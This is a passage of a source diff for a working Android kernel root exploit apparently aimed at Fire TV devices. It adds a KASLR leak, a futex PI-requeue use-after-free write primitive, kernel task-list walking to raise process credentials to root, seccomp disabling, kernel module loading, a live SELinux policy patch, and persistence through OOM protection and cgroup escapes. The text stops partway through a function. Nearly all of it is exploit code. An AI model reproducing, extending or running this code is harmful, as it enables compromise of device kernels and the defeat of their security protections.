@@ -15,8 +15,11 @@
 #include <sys/ioctl.h>
 #include <sys/mman.h>
 #include <sys/prctl.h>
+#include <sys/ptrace.h>
 #include <poll.h>
+#include <dirent.h>
 #include <sys/socket.h>
+#include <sys/stat.h>
 #include <sys/syscall.h>
 #include <sys/types.h>
 #include <sys/un.h>
@@ -53,7 +56,10 @@ static struct gl_profile g_profile;
 #define TASK_REAL_CRED_OFF (g_profile.layout.task_real_cred_off)
 #define TASK_CRED_OFF (g_profile.layout.task_cred_off)
 #define TASK_COMM_OFF (g_profile.layout.task_comm_off)
+#define TASK_PID_OFF (g_profile.layout.task_pid_off)
 #define TSK_PRIO_SEED (g_profile.layout.task_prio_off)
+#undef TSK_USAGE
+#define TSK_USAGE (g_profile.layout.task_usage_off ? g_profile.layout.task_usage_off : 0x28u)
 #define TSK_PI_ZERO_LO (g_profile.layout.task_pi_zero_off)
 #define TSK_PI_ZERO_HI (g_profile.layout.task_pi_zero_end_off)
 #define TSK_PI_ANCHOR (g_profile.layout.task_pi_blocked_off)
@@ -99,7 +105,21 @@ static struct gl_profile g_profile;
 
 static uint64_t g_leak_anchor;
 static uint64_t g_leak_slide;
-static uint32_t f_wait, f_pi_target, f_pi_chain;
+static uint64_t g_forced_slide;
+static int g_has_forced_slide;
+static int g_pgd_active;
+static gl_word g_pgd_target;
+static int g_probe_active;
+static gl_word g_probe_target;
+static unsigned g_probe_off;
+static uint64_t g_pgd_slide;
+/* Each exploit stage uses its own futex words so an orphaned owner thread
+ * from the kbase stage cannot hold the target lock needed by the root stage. */
+static uint32_t f_wait_set[8], f_pi_target_set[8], f_pi_chain_set[8];
+static int g_futex_stage;
+#define f_wait (f_wait_set[g_futex_stage])
+#define f_pi_target (f_pi_target_set[g_futex_stage])
+#define f_pi_chain (f_pi_chain_set[g_futex_stage])
 static atomic_int waiter_tid, waiter_ready, waiter_waiting, owner_started;
 static atomic_int consumer_go, consumer_done, consumer_launch;
 #if STAMP_SWEEP_METHODS
@@ -151,6 +171,30 @@ static const struct stamp_method stamp_methods[] = {
 #define STAMP_METHODS (sizeof(stamp_methods) / sizeof(stamp_methods[0]))
 #endif
 
+static void reset_stage_state(void) {
+    atomic_store(&waiter_tid, 0);
+    atomic_store(&waiter_ready, 0);
+    atomic_store(&waiter_waiting, 0);
+    atomic_store(&owner_started, 0);
+    atomic_store(&consumer_go, 0);
+    atomic_store(&consumer_done, 0);
+    atomic_store(&consumer_launch, 0);
+    atomic_store(&stamp_fresh, 0);
+#if STAMP_SWEEP_METHODS
+    atomic_store(&g_wrq_rc, 0);
+    atomic_store(&g_wrq_errno, 0);
+    atomic_store(&g_wrq_done, 0);
+#endif
+    g_stamp_hit = -1;
+    g_stamp_probes = 0;
+    g_pgd_active = 0;
+    g_pgd_target = 0;
+    g_probe_active = 0;
+    g_probe_target = 0;
+    g_probe_off = 0;
+}
+
+
 #if !STAMP_SWEEP_METHODS
 static unsigned g_stamp_cursor;
 static int g_stamp_pin = -1;
@@ -191,9 +235,6 @@ static long set_nice(int tid, int nice) {
 
 #if !STAMP_SWEEP_METHODS
 static const char *stamp_state_path(void) {
-    const char *env = getenv("GHOSTLOCK_STATE");
-    if (env && *env)
-        return env;
     return "/data/local/tmp/.ghostlock_stamp_arm32";
 }
 
@@ -241,16 +282,7 @@ static void stamp_state_load(void) {
 }
 
 static int prepare_stack_stamp(void) {
-    const char *env;
-    if (getenv("GHOSTLOCK_STAMP_RESET"))
-        unlink(stamp_state_path());
-    else
-        stamp_state_load();
-    if ((env = getenv("GHOSTLOCK_STAMP_OFFSET"))) {
-        int v = atoi(env);
-        g_stamp_offset = (v >= 0 && v + (int)STAMP_WAITER_LEN <= (int)STAMP_LEN) ? v : -1;
-        g_stamp_pin = -1;
-    }
+    stamp_state_load();
     if (g_profile.exploit.stamp_sync) {
         g_stamp_sync = 1;
         info("stamp handshake enabled, holding each stamp stable for the walk");
@@ -324,9 +356,6 @@ static void report_perf_access(void) {
 }
 
 static const char *stamp_state_path(void) {
-    const char *env = getenv("GHOSTLOCK_STATE");
-    if (env && *env)
-        return env;
 #if STAMP_COMPAT
     return "/data/local/tmp/.ghostlock_stamp_compat";
 #else
@@ -405,33 +434,21 @@ static void stamp_state_load(void) {
 }
 
 static int prepare_stack_stamp(void) {
-    const char *env;
-    if (getenv("GHOSTLOCK_STAMP_RESET"))
-        unlink(stamp_state_path());
-    else
-        stamp_state_load();
-    if ((env = getenv("GHOSTLOCK_STAMP_METHOD"))) {
-        int v = atoi(env);
-        if (v >= 0 && v < (int)STAMP_METHODS) {
-            g_stamp_validated = v;
-            g_stamp_attempted = (unsigned)v + 1u;
-        }
+    stamp_state_load();
+    if (g_profile.exploit.stamp_method &&
+        g_profile.exploit.stamp_method < STAMP_METHODS) {
+        int v = (int)g_profile.exploit.stamp_method;
+        g_stamp_validated = v;
+        g_stamp_attempted = (unsigned)v + 1u;
     }
-    if ((env = getenv("GHOSTLOCK_STAMP_OFFSET"))) {
-        int v = atoi(env);
-        g_stamp_offset = (v >= 0 && v + (int)STAMP_WAITER_LEN <= (int)STAMP_LEN) ? v : -1;
+    if (g_profile.exploit.stamp_offset &&
+        g_profile.exploit.stamp_offset + STAMP_WAITER_LEN <= STAMP_LEN) {
+        g_stamp_offset = (int)g_profile.exploit.stamp_offset;
     }
     if (g_stamp_offset < 0 && g_profile.exploit.stamp_cursor &&
         g_profile.exploit.stamp_cursor + STAMP_WAITER_LEN <= STAMP_LEN) {
         g_stamp_cursor = g_profile.exploit.stamp_cursor;
         g_stamp_resume = 0;
-    }
-    if (g_stamp_offset < 0 && (env = getenv("GHOSTLOCK_STAMP_CURSOR"))) {
-        int v = atoi(env);
-        if (v >= 0 && v + (int)STAMP_WAITER_LEN <= (int)STAMP_LEN) {
-            g_stamp_cursor = (unsigned)v;
-            g_stamp_resume = 0;
-        }
     }
     unsigned first = g_stamp_validated >= 0 ? (unsigned)g_stamp_validated : g_stamp_attempted;
     for (unsigned i = first; i < STAMP_METHODS; i++) {
@@ -477,6 +494,17 @@ static void stamp_fill(unsigned off, int nice) {
 #endif
 }
 
+#ifndef __NR_socketcall
+#define __NR_socketcall 102
+#endif
+#ifndef SYS_SETSOCKOPT
+#define SYS_SETSOCKOPT 14
+#endif
+
+static int stamp_setsockopt(int fd, int level, int optname, const void *optval, unsigned optlen) {
+    return setsockopt(fd, level, optname, optval, (socklen_t)optlen);
+}
+
 static void stamp_stack(void) {
     atomic_store(&consumer_go, 1);
     while (!atomic_load(&consumer_launch))
@@ -488,7 +516,7 @@ static void stamp_stack(void) {
 #endif
 #if STAMP_SWEEP_METHODS
     while (!atomic_load(&consumer_done)) {
-        setsockopt(stamp_sock, level, MCAST_JOIN_SOURCE_GROUP, STAMP_BUF, STAMP_USER_LEN);
+        stamp_setsockopt(stamp_sock, level, MCAST_JOIN_SOURCE_GROUP, STAMP_BUF, STAMP_USER_LEN);
         atomic_store(&stamp_fresh, 1);
         while (atomic_load(&stamp_fresh) && !atomic_load(&consumer_done))
             __asm__ volatile("yield" ::: "memory");
@@ -496,14 +524,14 @@ static void stamp_stack(void) {
 #else
     if (g_stamp_sync) {
         while (!atomic_load(&consumer_done)) {
-            setsockopt(stamp_sock, level, MCAST_JOIN_SOURCE_GROUP, stamp_buf, STAMP_LEN);
+            stamp_setsockopt(stamp_sock, level, MCAST_JOIN_SOURCE_GROUP, stamp_buf, STAMP_LEN);
             atomic_store(&stamp_fresh, 1);
             while (atomic_load(&stamp_fresh) && !atomic_load(&consumer_done))
                 __asm__ volatile("yield" ::: "memory");
         }
     } else {
         while (!atomic_load(&consumer_done))
-            setsockopt(stamp_sock, level, MCAST_JOIN_SOURCE_GROUP, stamp_buf, STAMP_LEN);
+            stamp_setsockopt(stamp_sock, level, MCAST_JOIN_SOURCE_GROUP, stamp_buf, STAMP_LEN);
     }
 #endif
     for (;;)
@@ -557,6 +585,7 @@ static void *owner_fn(void *unused) {
 }
 
 static int find_fake_fops_word(unsigned off, gl_word value);
+static int find_reclaim_value(unsigned off, gl_word value);
 static int patch_client_credentials(int client_fd, const char *comm);
 
 static int stamp_probe(int tid, unsigned off) {
@@ -598,7 +627,9 @@ static int stamp_probe(int tid, unsigned off) {
     if (ret)
         bad("stamp offset %u refused by sched_setattr, errno %d", off, errno);
     int hit;
-    if (g_leak_mode) {
+    if (g_probe_active) {
+        hit = find_reclaim_value(g_probe_off, g_probe_target) >= 0 ? (int)off : -1;
+    } else if (g_leak_mode) {
         uint64_t slide = gl_bootid_read_slide(g_leak_anchor);
         if (slide != GL_SLIDE_BAD) {
             g_leak_slide = slide;
@@ -606,6 +637,8 @@ static int stamp_probe(int tid, unsigned off) {
         } else {
             hit = -1;
         }
+    } else if (g_pgd_active) {
+        hit = find_reclaim_value(8, g_pgd_target) >= 0 ? (int)off : -1;
     } else {
         hit = find_fake_fops_word(STAMP_FOPS_WITNESS, ASHMEM_MISC_FOPS);
     }
@@ -919,7 +952,7 @@ static int root_client(int argc, char **argv) {
 }
 
 static int prepare_root_listener(void) {
-    int s = socket(AF_UNIX, SOCK_STREAM, 0);
+    int s = socket(AF_UNIX, SOCK_STREAM | SOCK_CLOEXEC, 0);
     struct sockaddr_un sa;
     memset(&sa, 0, sizeof(sa));
     sa.sun_family = AF_UNIX;
@@ -1241,7 +1274,8 @@ static int kernel_ptr(gl_word p) {
 }
 
 static int heap_ptr(gl_word p) {
-    return (uint64_t)p >= GL_HEAP_LOW && (uint64_t)p < GL_HEAP_HIGH && !(p & (GL_WORD - 1u));
+    gl_word high = g_dmap_mode ? 0xffffffff00000000ull : GL_HEAP_HIGH;
+    return (uint64_t)p >= GL_HEAP_LOW && (uint64_t)p < high && !(p & (GL_WORD - 1u));
 }
 
 #if GL_KERNEL64
@@ -1315,6 +1349,29 @@ static gl_word find_current_task(int fd) {
     unsigned matches = 0;
     prctl(PR_GET_NAME, self_comm, 0, 0, 0);
     return find_task_by_comm(fd, self_comm, &matches);
+}
+
+static gl_word find_task_by_pid(int fd, pid_t want) {
+    gl_word link = 0;
+    if (!kernel_read_word(fd, INIT_TASK_TASKS + GL_WORD, &link))
+        return 0;
+    for (unsigned count = 0; count < 4096; count++) {
+        if (link == INIT_TASK_TASKS || !heap_ptr(link))
+            break;
+        gl_word task = link - TASK_TASKS_OFF;
+        if (!heap_ptr(task))
+            break;
+        uint32_t pid = 0;
+        if (!kernel_read_u32(fd, task + TASK_PID_OFF, &pid))
+            break;
+        if (pid == (uint32_t)want)
+            return task;
+        gl_word prev = 0;
+        if (!kernel_read_word(fd, link + GL_WORD, &prev) || prev == link)
+            break;
+        link = prev;
+    }
+    return 0;
 }
 
 #define CRED_IDENTITY_WORDS (CRED_IDENTITY_LEN / 4u)
@@ -1540,7 +1597,7 @@ static int validate_loaded_profile(char *error, size_t error_size) {
         }
     const uint32_t offsets[] = {
         TASK_TASKS_OFF,  TASK_REAL_CRED_OFF, TASK_CRED_OFF,  TASK_COMM_OFF,
-        TSK_PRIO_SEED,   TSK_PI_ZERO_LO,     TSK_PI_ZERO_HI, TSK_PI_ANCHOR,
+        TASK_PID_OFF,    TSK_PRIO_SEED,      TSK_PI_ZERO_LO, TSK_PI_ZERO_HI, TSK_PI_ANCHOR,
     };
     for (unsigned i = 0; i < sizeof(offsets) / sizeof(offsets[0]); i++)
         if (offsets[i] >= 0x2000u || (offsets[i] & 3u)) {
@@ -1598,11 +1655,14 @@ static void usage(const char *program) {
     dprintf(2,
             "usage: %s [--no-shell]      root this device, then drop a root shell\n"
             "       %s --shell           another root shell from the running daemon\n"
+            "       %s --leak-only       only run the KASLR leak stage and print the slide\n"
+            "       %s --slide 0x...     use a previously leaked KASLR slide\n"
+            "       %s --kbase           leak the KASLR slide via pgd hijack, then root\n"
             "       %s --client CMD...   run one command through the daemon\n"
             "       %s --menu            open the Fire TV utility menu, rooting first if needed\n"
             "       %s --check           report whether this device is supported\n"
             "       %s --profiles        list the compiled-in profiles\n",
-            program, program, program, program, program, program);
+            program, program, program, program, program, program, program, program, program);
 }
 
 struct ota_cmd {
@@ -1770,7 +1830,13 @@ static int relocate_profile_for_kaslr(void) {
         bad("kaslr profile has no kernel_image_base to anchor the slide");
         return 0;
     }
-    uint64_t slide = leak_bootid_slide();
+    uint64_t slide;
+    if (g_has_forced_slide) {
+        slide = g_forced_slide;
+        info("using forced kaslr slide 0x%llx", (unsigned long long)slide);
+    } else {
+        slide = leak_bootid_slide();
+    }
     if (slide == GL_SLIDE_BAD) {
         bad("could not leak the kernel base, no boot_id gadget and perf sampling is blocked");
         return 0;
@@ -1792,6 +1858,494 @@ static int relocate_profile_for_kaslr(void) {
     g_profile.addr.configfs_write_file += slide;
     g_profile.addr.selinux_enforcing += slide;
     g_profile.addr.kernel_image_base += slide;
+    return 1;
+}
+
+static int apatch_module_loaded(const char *name) {
+    int fd = open("/proc/modules", O_RDONLY | O_CLOEXEC);
+    if (fd < 0)
+        return 0;
+    char buf[4096];
+    ssize_t n = read(fd, buf, sizeof(buf) - 1);
+    close(fd);
+    if (n <= 0)
+        return 0;
+    buf[n] = 0;
+    size_t len = strlen(name);
+    for (char *p = buf; p && *p; p = strchr(p, '\n') ? strchr(p, '\n') + 1 : NULL) {
+        if (!strncmp(p, name, len) && p[len] == ' ')
+            return 1;
+    }
+    return 0;
+}
+
+static int apatch_copy_file(const char *src, const char *dst, mode_t mode) {
+    int in = open(src, O_RDONLY | O_CLOEXEC);
+    if (in < 0)
+        return 0;
+    int out = open(dst, O_WRONLY | O_CREAT | O_TRUNC | O_CLOEXEC, mode);
+    if (out < 0) {
+        close(in);
+        return 0;
+    }
+    char buf[65536];
+    ssize_t n;
+    int ok = 1;
+    while ((n = read(in, buf, sizeof(buf))) > 0) {
+        ssize_t off = 0;
+        while (off < n) {
+            ssize_t w = write(out, buf + off, (size_t)(n - off));
+            if (w <= 0) {
+                ok = 0;
+                break;
+            }
+            off += w;
+        }
+        if (!ok)
+            break;
+    }
+    if (n < 0)
+        ok = 0;
+    close(in);
+    close(out);
+    if (ok) {
+        chmod(dst, mode);
+        chown(dst, 0, 0);
+    }
+    return ok;
+}
+
+static int apatch_run_wait(char *const argv[]) {
+    pid_t pid = fork();
+    if (pid < 0)
+        return 0;
+    if (pid == 0) {
+        execv(argv[0], argv);
+        _exit(127);
+    }
+    int status = 0;
+    while (waitpid(pid, &status, 0) < 0 && errno == EINTR) {
+    }
+    return WIFEXITED(status) && WEXITSTATUS(status) == 0;
+}
+
+static uint32_t g_task_seccomp_off;
+static int disable_current_seccomp(int fd, gl_word task) {
+    if (!g_task_seccomp_off)
+        return 0;
+    gl_word flags = 0;
+    if (!kernel_read_word(fd, task, &flags))
+        return 0;
+    gl_word new_flags = flags & ~(1ull << 11);
+    gl_word sec = 0;
+    if (!kernel_read_word(fd, task + g_task_seccomp_off, &sec))
+        return 0;
+    if (!(flags & (1ull << 11)) && sec == 0)
+        return 1;
+    if (new_flags != flags &&
+        kernel_write_data(fd, task, &new_flags, sizeof(new_flags), 0x20) !=
+            (ssize_t)sizeof(new_flags))
+        return 0;
+    if (sec) {
+        uint8_t zeros[16] = {0};
+        if (kernel_zero_once(fd, task + g_task_seccomp_off, zeros, sizeof(zeros)) !=
+            (ssize_t)sizeof(zeros))
+            return 0;
+    }
+    good("seccomp disabled for current task");
+    return 1;
+}
+
+static void set_oom_score_adj_pid(pid_t pid, int value) {
+    char path[64];
+    char buf[16];
+    snprintf(path, sizeof(path), "/proc/%d/oom_score_adj", (int)pid);
+    int n = snprintf(buf, sizeof(buf), "%d", value);
+    int fd = open(path, O_WRONLY | O_CLOEXEC);
+    if (fd >= 0) {
+        ssize_t w = write(fd, buf, (size_t)n);
+        (void)w;
+        close(fd);
+    }
+}
+
+static pid_t proc_ppid(pid_t pid) {
+    char path[64];
+    char buf[512];
+    snprintf(path, sizeof(path), "/proc/%d/stat", (int)pid);
+    int fd = open(path, O_RDONLY | O_CLOEXEC);
+    if (fd < 0)
+        return 0;
+    ssize_t n = read(fd, buf, sizeof(buf) - 1);
+    close(fd);
+    if (n <= 0)
+        return 0;
+    buf[n] = 0;
+    char *rp = strrchr(buf, ')');
+    if (!rp || rp[1] != ' ')
+        return 0;
+    char state;
+    int ppid = 0;
+    if (sscanf(rp + 2, "%c %d", &state, &ppid) != 2)
+        return 0;
+    return (pid_t)ppid;
+}
+
+static void protect_kbase_tree(void) {
+    const char *env = getenv("GHOSTLOCK_KBASE_CHILD");
+    if (!env || !*env)
+        return;
+    pid_t kc = (pid_t)atoi(env);
+    if (kc <= 1)
+        return;
+    set_oom_score_adj_pid(kc, -1000);
+    DIR *dir = opendir("/proc");
+    if (!dir)
+        return;
+    struct dirent *de;
+    unsigned protected = 0;
+    while ((de = readdir(dir))) {
+        char *end = NULL;
+        long pid = strtol(de->d_name, &end, 10);
+        if (!end || *end || pid <= 1 || pid == (long)kc)
+            continue;
+        if (proc_ppid((pid_t)pid) == kc) {
+            set_oom_score_adj_pid((pid_t)pid, -1000);
+            protected++;
+        }
+    }
+    closedir(dir);
+    info("protected kbase tree pid %d (+%u children) from OOM/LMK", (int)kc, protected);
+}
+
+static int root_task_by_pid(int fd, pid_t pid) {
+    gl_word task = find_task_by_pid(fd, pid);
+    if (!task) {
+        bad("cannot find task pid %d in task list", (int)pid);
+        return 0;
+    }
+    gl_word cred = 0;
+    uint32_t identity[CRED_IDENTITY_WORDS] = {0};
+    if (!kernel_read_word(fd, task + TASK_CRED_OFF, &cred) || !kernel_ptr(cred) ||
+        !read_credential_identity(fd, cred, identity)) {
+        bad("cannot read credentials of pid %d", (int)pid);
+        return 0;
+    }
+    if (!patch_task_credentials(fd, task, identity[0], identity[1])) {
+        bad("cannot patch credentials of pid %d", (int)pid);
+        return 0;
+    }
+    good("pid %d credentials raised to root (survives app update/force-stop)", (int)pid);
+    return 1;
+}
+
+static void move_pid_to_root_cgroups(pid_t pid) {
+    static const char *const paths[] = {
+        "/dev/cpuctl/tasks",
+        "/dev/cpuset/tasks",
+        "/dev/memcg/tasks",
+        "/dev/stune/tasks",
+        "/acct/tasks",
+        "/dev/cg2_bpf/cgroup.procs",
+    };
+    char tids[128][16];
+    unsigned nt = 0;
+    char tdir[64];
+    snprintf(tdir, sizeof(tdir), "/proc/%d/task", (int)pid);
+    DIR *dir = opendir(tdir);
+    if (dir) {
+        struct dirent *de;
+        while ((de = readdir(dir)) && nt < sizeof(tids) / sizeof(tids[0])) {
+            char *end = NULL;
+            long tid = strtol(de->d_name, &end, 10);
+            if (!end || *end || tid <= 0)
+                continue;
+            snprintf(tids[nt], sizeof(tids[nt]), "%ld", tid);
+            nt++;
+        }
+        closedir(dir);
+    }
+    if (!nt) {
+        snprintf(tids[0], sizeof(tids[0]), "%d", (int)pid);
+        nt = 1;
+    }
+    unsigned moved = 0, total = 0;
+    for (unsigned i = 0; i < sizeof(paths) / sizeof(paths[0]); i++) {
+        int fd = open(paths[i], O_WRONLY | O_CLOEXEC);
+        if (fd < 0)
+            continue;
+        total++;
+        unsigned ok = 0;
+        for (unsigned t = 0; t < nt; t++) {
+            size_t len = strlen(tids[t]);
+            ssize_t w = write(fd, tids[t], len);
+            if (w == (ssize_t)len)
+                ok++;
+        }
+        if (ok == nt)
+            moved++;
+        close(fd);
+    }
+    if (moved)
+        info("moved pid %d (%u tasks) out of app cgroups (%u/%u controllers)", (int)pid,
+             nt, moved, total);
+    else
+        bad("could not move pid %d out of app cgroups", (int)pid);
+}
+
+static void root_kbase_tree(int fd) {
+    const char *kc = getenv("GHOSTLOCK_KBASE_CHILD");
+    const char *bc = getenv("GHOSTLOCK_KBASE_B_CHILD");
+    if (kc && *kc) {
+        pid_t pid = (pid_t)atoi(kc);
+        if (pid > 1) {
+            root_task_by_pid(fd, pid);
+            move_pid_to_root_cgroups(pid);
+        }
+    }
+    if (bc && *bc) {
+        pid_t b = (pid_t)atoi(bc);
+        if (b > 1) {
+            root_task_by_pid(fd, b);
+            move_pid_to_root_cgroups(b);
+        }
+    }
+}
+
+static int restore_ashmem_misc_fops(int afd) {
+    gl_word real = ASHMEM_FOPS;
+    if (kernel_write_data(afd, ASHMEM_MISC_FOPS, &real, sizeof(real), 0x60) !=
+        (ssize_t)sizeof(real)) {
+        bad("could not restore ashmem_misc.fops, errno %d", errno);
+        return 0;
+    }
+    good("ashmem fops restored to real ashmem_fops");
+    return 1;
+}
+
+static pid_t apd_uid_listener_pid(void) {
+    DIR *dir = opendir("/proc");
+    if (!dir)
+        return 0;
+    struct dirent *de;
+    pid_t found = 0;
+    while ((de = readdir(dir))) {
+        char *end = NULL;
+        long pid = strtol(de->d_name, &end, 10);
+        if (!end || *end || pid <= 1)
+            continue;
+        char path[64];
+        snprintf(path, sizeof(path), "/proc/%ld/cmdline", pid);
+        int fd = open(path, O_RDONLY | O_CLOEXEC);
+        if (fd < 0)
+            continue;
+        char buf[256];
+        ssize_t n = read(fd, buf, sizeof(buf) - 1);
+        close(fd);
+        if (n <= 0)
+            continue;
+        buf[n] = 0;
+        int has_apd = 0;
+        int has_listener = 0;
+        char *p = buf;
+        char *limit = buf + n;
+        while (p < limit) {
+            size_t len = strnlen(p, (size_t)(limit - p));
+            if (len == 0) {
+                p++;
+                continue;
+            }
+            if (!strcmp(p, "/data/adb/apd"))
+                has_apd = 1;
+            else if (!strcmp(p, "uid-listener"))
+                has_listener = 1;
+            p += len + 1;
+        }
+        if (has_apd && has_listener) {
+            found = (pid_t)pid;
+            break;
+        }
+    }
+    closedir(dir);
+    return found;
+}
+
+static int setup_apatch(void) {
+    const char *kp = getenv("GHOSTLOCK_KPATCH");
+    if (!kp || !*kp)
+        kp = "/data/local/tmp/kernelpatch.ko";
+    const char *apd_src = getenv("GHOSTLOCK_APD");
+    if (!apd_src || !*apd_src)
+        apd_src = "/data/local/tmp/apd";
+
+    info("apatch: kernelpatch module %s", kp);
+    if (!apatch_module_loaded("kernelpatch")) {
+        int fd = open(kp, O_RDONLY | O_CLOEXEC);
+        if (fd < 0) {
+            bad("apatch: cannot open %s, errno %d", kp, errno);
+            return 0;
+        }
+        errno = 0;
+        long r = syscall(__NR_finit_module, fd, "", 0);
+        int e = errno;
+        close(fd);
+        if (r < 0 && e != EEXIST) {
+            bad("apatch: finit_module failed, errno %d", e);
+            return 0;
+        }
+        good("apatch: kernelpatch module loaded");
+    } else {
+        info("apatch: kernelpatch already loaded");
+    }
+    for (int i = 0; i < 50 && access("/system/bin/kp", X_OK); i++)
+        usleep(10000);
+    if (access("/system/bin/kp", X_OK)) {
+        bad("apatch: /system/bin/kp missing after module load, errno %d", errno);
+        return 0;
+    }
+    mkdir("/data/adb", 0700);
+    mkdir("/data/adb/ap", 0700);
+    mkdir("/data/adb/ap/bin", 0755);
+    mkdir("/data/adb/ap/log", 0755);
+    if (access("/data/adb/apd", X_OK)) {
+        if (!apatch_copy_file(apd_src, "/data/adb/apd", 0755)) {
+            bad("apatch: cannot deploy apd from %s, errno %d", apd_src, errno);
+            return 0;
+        }
+        good("apatch: apd deployed from %s", apd_src);
+    }
+    chmod("/data/adb/apd", 0755);
+    chown("/data/adb/apd", 0, 0);
+
+    const char *busybox_src = getenv("GHOSTLOCK_BUSYBOX");
+    if (!busybox_src || !*busybox_src)
+        busybox_src = "/data/local/tmp/busybox";
+    if (access("/data/adb/ap/bin/busybox", X_OK)) {
+        if (!apatch_copy_file(busybox_src, "/data/adb/ap/bin/busybox", 0755)) {
+            bad("apatch: cannot deploy busybox from %s, errno %d", busybox_src, errno);
+            return 0;
+        }
+        good("apatch: busybox deployed from %s", busybox_src);
+    }
+    chmod("/data/adb/ap/bin/busybox", 0755);
+    chown("/data/adb/ap/bin/busybox", 0, 0);
+    if (access("/data/adb/ap/bin/unzip", X_OK)) {
+        char *bb_argv[] = {"/data/adb/ap/bin/busybox", "--install", "-s",
+                           "/data/adb/ap/bin", NULL};
+        if (!apatch_run_wait(bb_argv))
+            bad("apatch: busybox --install failed");
+        else
+            good("apatch: busybox applets installed");
+    }
+    symlink("/data/adb/apd", "/data/adb/ap/bin/magiskpolicy");
+    symlink("/data/adb/apd", "/data/adb/ap/bin/resetprop");
+
+    char *sepolicy_argv[] = {"/data/adb/apd", "sepolicy", "--magisk", "--live", NULL};
+    if (!apatch_run_wait(sepolicy_argv)) {
+        bad("apatch: apd sepolicy --magisk --live failed");
+        return 0;
+    }
+    good("apatch: sepolicy --magisk --live applied");
+
+    pid_t existing = apd_uid_listener_pid();
+    if (existing > 0) {
+        set_oom_score_adj_pid(existing, -1000);
+        move_pid_to_root_cgroups(existing);
+        info("apatch: uid-listener already running pid %d", (int)existing);
+        good("apatch: /system/bin/kp ready");
+        return 1;
+    }
+
+    pid_t listener = fork();
+    if (listener < 0) {
+        bad("apatch: cannot fork uid-listener, errno %d", errno);
+        return 0;
+    }
+    if (listener == 0) {
+        setsid();
+        set_oom_score_adj_pid(getpid(), -1000);
+        move_pid_to_root_cgroups(getpid());
+        if (root_listener >= 0)
+            close(root_listener);
+        if (bind_listener >= 0)
+            close(bind_listener);
+        if (lm_listener >= 0)
+            close(lm_listener);
+        if (g_krw_fd >= 0)
+            close(g_krw_fd);
+        int dn = open("/dev/null", O_RDWR);
+        if (dn >= 0) {
+            dup2(dn, 0);
+            dup2(dn, 1);
+            dup2(dn, 2);
+            if (dn > 2)
+                close(dn);
+        }
+        char *argv[] = {"/data/adb/apd", "uid-listener", NULL};
+        execv("/data/adb/apd", argv);
+        _exit(127);
+    }
+    info("apatch: uid-listener started pid %d", listener);
+    good("apatch: /system/bin/kp ready");
+    return 1;
+}
+
+static int run_stamp_cycle(void) {
+    pthread_t w, o, c;
+    if (pthread_create(&w, NULL, waiter_fn, NULL) ||
+        pthread_create(&o, NULL, owner_fn, NULL) ||
+        pthread_create(&c, NULL, consumer_fn, NULL)) {
+        bad("cannot start stamp threads");
+        return -1;
+    }
+    while (!atomic_load(&waiter_waiting) || !atomic_load(&owner_started))
+        usleep(1000);
+    usleep(200000);
+    errno = 0;
+    syscall(__NR_futex, &f_wait, FUTEX_CMP_REQUEUE_PI, 1, (void *)1, &f_pi_target, 0);
+    if (errno != EDEADLK)
+        bad("cmp_requeue_pi returned errno %d, wanted %d", errno, EDEADLK);
+    unsigned waited = 0;
+    while (!atomic_load(&consumer_done) && waited < STAMP_WAIT_MS) {
+        usleep(1000);
+        waited++;
+    }
+    if (!atomic_load(&consumer_done)) {
+        bad("pi chain walk is spinning, reboot the device");
+        return -1;
+    }
+    int hit = g_stamp_hit;
+    if (hit < 0 && g_probe_active)
+        hit = find_reclaim_value(g_probe_off, g_probe_target) >= 0 ? 0 : -1;
+    return hit;
+}
+
+static int perform_preset_write(gl_word page_base, gl_word target, unsigned slot) {
+    if (slot >= RECLAIM_WRITE_SLOT_COUNT || g_futex_stage >= 7) {
+        bad("no futex stage/slot available for preset write");
+        return 0;
+    }
+    g_futex_stage++;
+    reset_stage_state();
+    gl_word lock = page_base + RECLAIM_WRITE_SLOT_BASE + slot * RECLAIM_WRITE_SLOT_STRIDE;
+    memset(payload, 0, sizeof(payload));
+    slab_word(payload, RTW_PARENT_COLOR, g_fake_fops);
+    slab_word(payload, RTW_RB_RIGHT, 0);
+    slab_word(payload, RTW_RB_LEFT, target);
+    slab_word(payload, RTW_TASK, PI_TASK);
+    slab_word(payload, RTW_LOCK, lock);
+    slab_u32(payload, RTW_PRIO, 0x7fffffffu);
+    g_probe_target = target;
+    g_probe_off = RECLAIM_FOPS_OFF + RTW_RB_RIGHT;
+    g_probe_active = 1;
+    stamp_fill(STAMP_LEN, STAMP_NICE_A);
+    int hit = run_stamp_cycle();
+    g_probe_active = 0;
+    if (hit < 0) {
+        bad("preset UAF write to 0x%llx did not land", GL_A(target));
+        return 0;
+    }
+    info("preset UAF zero byte %u -> 0x%llx", slot, GL_A(target));
     return 1;
 }
 
@@ -1825,6 +2379,7 @@ static int gl_finish_root(const struct gl_runtime *runtime, int no_shell, int wa
     }
     if (daemon == 0) {
         setsid();
+        set_oom_score_adj_pid(getpid(), -1000);
         int dn = open("/dev/null", O_RDWR);
         if (dn >= 0) {
             dup2(dn, 0);
@@ -1856,6 +2411,198 @@ static int gl_finish_root(const struct gl_runtime *runtime, int no_shell, int wa
 
 #include "gl_ldisc.h"
 
+
+static pid_t g_live_child_pid;
+
+static void kill_live_child(pid_t pid) {
+    if (pid <= 0)
+        return;
+    kill(pid, SIGKILL);
+    int st;
+    while (waitpid(pid, &st, 0) < 0 && errno == EINTR) {
+    }
+}
+
+static int run_kbase_stage(void) {
+    g_futex_stage = 0;
+    g_live_child_pid = 0;
+    reset_stage_state();
+    if (!prepare_stack_stamp()) {
+        bad("cannot prepare the stack stamp socket, errno %d", errno);
+        return 0;
+    }
+    if (!prepare_reclaimed_page()) {
+        bad("cannot prepare a controlled kernel page");
+        return 0;
+    }
+    gl_word page_base = g_last_page_base;
+    good("controlled page 0x%llx (leaked mm 0x%llx)", GL_A(page_base), GL_A(g_last_leaked_mm));
+
+    int dp[2];
+    if (pipe(dp)) {
+        bad("pipe failed, errno %d", errno);
+        return 0;
+    }
+    int fl = fcntl(dp[1], F_GETFL, 0);
+    if (fl < 0 || fcntl(dp[1], F_SETFL, fl | O_NONBLOCK) < 0) {
+        bad("pipe fcntl failed, errno %d", errno);
+        return 0;
+    }
+    char fillbuf[4096];
+    memset(fillbuf, 'P', sizeof(fillbuf));
+    size_t filler = 0;
+    for (;;) {
+        ssize_t n = write(dp[1], fillbuf, sizeof(fillbuf));
+        if (n > 0) {
+            filler += (size_t)n;
+            continue;
+        }
+        if (errno == EAGAIN)
+            break;
+        bad("pipe fill failed, errno %d", errno);
+        return 0;
+    }
